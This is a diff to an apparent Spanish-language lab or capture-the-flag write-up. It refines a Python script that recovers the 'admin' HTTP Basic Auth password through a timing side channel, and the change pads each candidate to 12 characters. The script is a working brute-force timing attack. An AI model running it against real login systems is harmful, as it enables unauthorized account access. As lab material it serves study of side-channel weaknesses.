@@ -28,6 +28,13 @@ Objetivo: Explotar diferencias de tiempo en la validación de contraseñas.
 > ambiguo** (el candidato ganador no se despega claramente del segundo), repetir la medición con
 > muchas más muestras pero nada más que sobre los 5 candidatos más prometedores — así no hay que
 > gastar miles de requests de más en las posiciones donde la señal ya es clara.
+>
+> **Otro posible problema (preventivo)**: el enunciado avisa que el password siempre tiene 12
+> caracteres y que mandar un candidato más corto podría hacer que el server lo rechace por
+> longitud antes de comparar carácter a carácter — eso tapa la señal de timing por completo. No
+> nos pasó en la práctica (el server comparó igual), pero el script ahora paddea cada candidato
+> a los 12 caracteres (con `X` de relleno, que no pertenece al alfabeto de la password real) para
+> no depender de que el chequeo de longitud sea laxo.
 
 ### Crear el script
 
@@ -37,6 +44,8 @@ import requests
 import string
 
 URL = "http://10.168.192.7:7138"
+PASSWORD_LENGTH = 12
+PAD_CHAR = "X"        # relleno para mandar siempre 12 caracteres (evita rechazo por longitud)
 BASE_REPEATS = 25     # primera pasada, barata, sobre los 62 caracteres
 REFINE_REPEATS = 150  # segunda pasada, solo si hay ambiguedad, sobre 5 candidatos
 MARGIN = 1.15         # si top1 < top2 * MARGIN, se considera ambiguo
@@ -45,15 +54,19 @@ CHARS = string.ascii_lowercase + string.ascii_uppercase + string.digits
 
 session = requests.Session()  # keep-alive: reusa UNA conexion TCP para todo (10x mas rapido)
 
-def sample(password: str, repeats: int):
+def padded(candidate: str) -> str:
+    # Siempre 12 caracteres: así nunca se rechaza por longitud antes de comparar.
+    return candidate + PAD_CHAR * (PASSWORD_LENGTH - len(candidate))
+
+def sample(candidate: str, repeats: int):
     best = None
     for _ in range(repeats):
         try:
-            r = session.get(URL, auth=("admin", password), timeout=TIMEOUT)
+            r = session.get(URL, auth=("admin", padded(candidate)), timeout=TIMEOUT)
         except requests.exceptions.RequestException:
             continue  # request puntual fallida: la descartamos y seguimos
         if r.status_code != 401:
-            return None, r  # contraseña encontrada
+            return None, r  # contraseña encontrada (solo puede pasar en la última posición)
         t = r.elapsed.total_seconds()
         if best is None or t < best:
             best = t
@@ -97,7 +110,7 @@ def main():
             candidates = [c for _, c in scores[:5]]
             refined = []
             for c in candidates:
-                t, r = sample(password + c, REFINE_REPEATS)
+                t, r = sample(password + c, REFINE_REPEATS)  # sample() paddea a 12 por dentro
                 if r is not None:
                     print(password + c)
                     return
